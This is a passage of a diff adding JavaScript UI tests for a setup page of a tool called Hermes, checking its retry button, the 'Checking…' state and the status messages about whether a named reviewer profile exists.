+    assert.match(text, said)
+    assert.doesNotMatch(text, stale)
+    assert.deepEqual(setupCode(read), [])
+  }
+  // The status line's own retry, shown when the read failed, re-checks the boxes as Check again does.
+  const retried = await harness()
+  retried.queries.setup = { ...retried.good(kept()), isError: true, error: new Error('offline') }
+  retried.render('page')
+  retried.respond({ step: 'try', problems: {}, terminal: [], command: 'hermes dk start --repo=acme/widgets --reviewer-profile=rev',
+    profiles: { reviewer_profile: { ...missing, exists: true, commands: [] } } })
+  const retry = retried.buttons(retried.tree()).filter(b => b.props.children === 'Retry' || b.props.children === 'Refresh')
+  assert.equal(retry.length, 1)
+  retry[0].props.onClick()
+  await setupSettle()
+  assert.equal(retried.setupCalls.length, 1)
+  assert.match(retried.text(retried.tree()), /Hermes has a profile named rev\./)
+  // A box that names no profile, or another than the one kept, says nothing of either kind.
+  const other = await harness()
+  other.queries.setup = { ...other.good(kept()), isFetching: true }
+  other.render('page')
+  setupInputs(other)[2].props.onChange({ target: { value: 'someone-else' } })
+  assert.doesNotMatch(other.text(other.tree()), /Checking whether Hermes|was not checked|profile named/)
+  setupInputs(other)[2].props.onChange({ target: { value: '' } })
+  assert.doesNotMatch(other.text(other.tree()), /Checking whether Hermes|was not checked|profile named/)
+  // Nor does an empty profile box while a command for the other boxes is out, or after it failed.
+  other.respond(new Promise(() => {}))
+  setupButton(other, 'Show the command').props.onClick()
+  assert.ok(setupButton(other, 'Checking…'))
+  assert.doesNotMatch(other.text(other.tree()), /Checking whether Hermes|was not checked/)
+})
